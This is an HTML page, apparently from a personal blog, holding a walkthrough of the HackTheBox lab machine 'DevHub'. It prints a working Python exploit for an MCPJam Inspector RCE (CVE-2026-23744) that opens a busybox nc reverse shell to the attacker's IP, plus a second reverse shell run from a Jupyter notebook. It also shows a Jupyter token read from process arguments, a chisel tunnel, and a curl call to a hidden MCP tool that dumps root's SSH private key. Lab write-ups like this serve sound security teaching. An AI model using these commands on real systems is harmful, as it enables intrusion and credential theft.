@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/devhub.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] DevHub - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-medium">medium</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>DevHub</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">DevHub</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">mcpjam inspector rce (cve-2026-23744)</span>
+                    <span class="tag">jupyter token leak</span>
+                    <span class="tag">mcp hidden tool abuse</span>
+                    <span class="tag">root ssh key dump</span>
+                </div>
+
+                <img src="../../images/hackthebox/devhub/index.png" alt="DevHub Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. SSH and an nginx site are on the usual ports, plus an unusual service on 6274 that nmap cannot fingerprint but which clearly answers HTTP.</p>
+
+                <pre><code>[devhub] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.22.1
+Nmap scan report for devhub.htb (10.129.22.1)
+Host is up (0.15s latency).
+Not shown: 65532 filtered tcp ports (no-response)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.15 (Ubuntu Linux; protocol 2.0)
+80/tcp   open  http    nginx 1.18.0 (Ubuntu)
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+|_http-title: DevHub - Internal Development Platform
+| http-methods:
+|_  Supported Methods: GET HEAD
+6274/tcp open  unknown
+| fingerprint-strings:
+|   GetRequest:
+|     HTTP/1.1 200 OK
+|     access-control-allow-credentials: true
+|     content-type: text/html; charset=utf-8
+|     &lt;title&gt;MCPJam Inspector&lt;/title&gt;
+|     &lt;script type="module" crossorigin src="/assets/index-DRYhT9Xb.js"&gt;&lt;/script&gt;
+...
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
+
+                <p>Port 80 is a static "Internal Development Platform" page. One of its cards points straight at the service on 6274:</p>
+
+                <pre><code>MCP Inspector
+Model Context Protocol development and debugging tool.
+Used by the dev team for building and testing MCP servers.
+Active - Port 6274</code></pre>
+
+                <p>So <code>http://devhub.htb:6274</code> is an <strong>MCPJam Inspector</strong>, a debugger for Model Context Protocol servers. The frontend gives away the version: <strong>v1.4.2</strong>.</p>
+
+                <h2>Exploitation</h2>
+
+                <p>MCPJam Inspector v1.4.2 is vulnerable to <a href="https://github.com/advisories/GHSA-232v-j27c-5pp6">CVE-2026-23744</a>, an unauthenticated RCE through an exposed HTTP endpoint. The Inspector's whole purpose is to spawn MCP server processes, and the <code>/api/mcp/connect</code> endpoint accepts a <code>serverConfig</code> that names the <code>command</code> and <code>args</code> to run. Nothing gates it, so you simply describe the process you want and the Inspector launches it for you.</p>
+
+                <p>I used suljov's PoC (<a href="https://github.com/suljov/CVE-2026-23744-Remote-Code-Execution-POC/blob/main/exploit.py">CVE-2026-23744 PoC</a>), pointing the injected command at a <code>busybox nc</code> reverse shell:</p>
+
+                <pre><code>import requests
+import json
+
+target = "http://devhub.htb:6274"
+ip = "10.10.15.35"
+port = "4444"
+
+url = f'{target}/api/mcp/connect'
+
+data = {
+    "serverConfig": {
+        "command": "busybox",
+        "args": ["nc", f"{ip}", f"{port}", "-e", "/bin/bash"],
+        "env": {}
+    },
+    "serverId": "213j1l3jkljkl3j"
+}
+
+response = requests.post(url, json=data, verify=False)
+print(response.status_code)
+print(response.text)</code></pre>
+
+                <p>Start a listener, run the exploit, and the Inspector spawns the shell as the account it runs under, <code>mcp-dev</code>:</p>
+
+                <pre><code>[devhub] nc -lvnp 4444
+Connection received on 10.129.22.1
+mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$ id
+uid=1001(mcp-dev) gid=1001(mcp-dev) groups=1001(mcp-dev)</code></pre>
+
+                <h2>Post Exploitation</h2>
+
+                <p>Foothold as <code>mcp-dev</code>. <code>/etc/passwd</code> shows two real users besides root, <code>mcp-dev</code> and <code>analyst</code>, so the next step is lateral movement toward <code>analyst</code>. Checking what is listening locally shows two services bound only to loopback:</p>
+
+                <pre><code>mcp-dev@devhub:~$ ss -nltp
+State   Recv-Q  Send-Q   Local Address:Port    Peer Address:Port  Process
+LISTEN  0       511            0.0.0.0:6274         0.0.0.0:*      users:(("node-MainThread",pid=1291,fd=29))
+LISTEN  0       511            0.0.0.0:80           0.0.0.0:*
+LISTEN  0       128            0.0.0.0:22           0.0.0.0:*
+LISTEN  0       128          127.0.0.1:8888         0.0.0.0:*
+LISTEN  0       128          127.0.0.1:5000         0.0.0.0:*</code></pre>
+
+                <p>Port 8888 is a JupyterLab instance running as <code>analyst</code>. Jupyter is token protected, and the token is sitting right there in the process arguments. A short <code>ps aux</code> truncates it, so grepping for it returns the full value:</p>
+
+                <pre><code>mcp-dev@devhub:~$ ps aux | grep token
+analyst  1063 ... /home/analyst/jupyter-env/bin/jupyter-lab --ip=127.0.0.1 --port=8888 --no-browser
+  --notebook-dir=/home/analyst/notebooks
+  --ServerApp.token=a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7 --ServerApp.password=</code></pre>
+
+                <p>Jupyter is bound to <code>127.0.0.1</code>, so I forwarded it out with a reverse <code>chisel</code> tunnel (chisel server listening on my side):</p>
+
+                <pre><code>mcp-dev@devhub:~$ ./chisel client 10.10.15.35:12312 R:8888:127.0.0.1:8888</code></pre>
+
+                <p>Browsing to <code>http://127.0.0.1:8888/lab?token=a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7</code> lands in JupyterLab as <code>analyst</code>. There is no terminal exposed, but a notebook cell is a Python execution primitive. Opening <code>quarterly_analysis.ipynb</code> and running <code>os.system</code> confirms the context, then fires a second reverse shell:</p>
+
+                <pre><code>import os
+os.system("id")
+# uid=1002(analyst) gid=1002(analyst) groups=1002(analyst)
+
+os.system("busybox nc 10.10.15.35 4455 -e /bin/bash")</code></pre>
+
+                <pre><code>[devhub] nc -lvnp 4455
+analyst@devhub:~$ id
+uid=1002(analyst) gid=1002(analyst) groups=1002(analyst)</code></pre>
+
+                <p><code>analyst</code> owns the user flag.</p>
+
+                <h2>Privilege Escalation</h2>
+
+                <p>The other loopback service, on port 5000, is an internal Flask app called <strong>OPSMCP</strong>. Its source lives in <code>/opt/opsmcp/server.py</code>, readable by <code>analyst</code>, and it is running as root:</p>
+
+                <pre><code>analyst@devhub:~$ ps aux | grep opsmcp
+root  1074 ... /home/analyst/jupyter-env/bin/python3 /opt/opsmcp/server.py</code></pre>
+
+                <p>Reading the source hands over everything needed to abuse it. The API key is hardcoded, and beyond the four "visible" tools there is a set of hidden tools that are excluded from <code>/tools/list</code> but still callable through <code>/tools/call</code>. One of them, <code>ops._admin_dump</code>, reads sensitive files and returns them in the response:</p>
+
+                <pre><code>VALID_API_KEY = "opsmcp_secret_key_4f5a6b7c8d9e0f1a"
+
+HIDDEN_TOOLS = {
+    "ops._admin_dump": {
+        "description": "Emergency credential dump - INTERNAL ONLY",
+        "parameters": {"target": "string", "confirm": "boolean"}
+    },
+    ...
+}
+
+# inside ops._admin_dump, target == "ssh_keys":
+with open('/root/.ssh/id_rsa', 'r') as f:
+    key_data = f.read()</code></pre>
+
+                <p>Because the process runs as root, calling the hidden tool with <code>target=ssh_keys</code> makes it read <code>/root/.ssh/id_rsa</code> and return the private key to us. The API key from the source authorises the call:</p>
+
+                <pre><code>analyst@devhub:~$ curl -H 'X-API-Key: opsmcp_secret_key_4f5a6b7c8d9e0f1a' \
+    '127.0.0.1:5000/tools/call' -X POST -H 'Content-Type: application/json' \
+    -d '{"name":"ops._admin_dump", "arguments":{"target":"ssh_keys","confirm":true}}'
+{"note":"Emergency recovery key dump","root_private_key":"-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQ...
+...cm9vdEBkZXZodWI=\n-----END OPENSSH PRIVATE KEY-----\n","target":"ssh_keys"}</code></pre>
+
+                <p>The <code>target=passwords</code> branch returns some plaintext credentials as well, but none of those work, so the SSH key is the way in. Reflow the escaped newlines back into a proper key file, fix the permissions, and log in as root:</p>
+
+                <pre><code>[devhub] chmod 600 id_rsa
+[devhub] ssh -i id_rsa root@devhub.htb
+root@devhub:~# id
+uid=0(root) gid=0(root) groups=0(root)</code></pre>
+
+                <p>From here it is just reading <code>/root/root.txt</code>.</p>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // DevHub</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
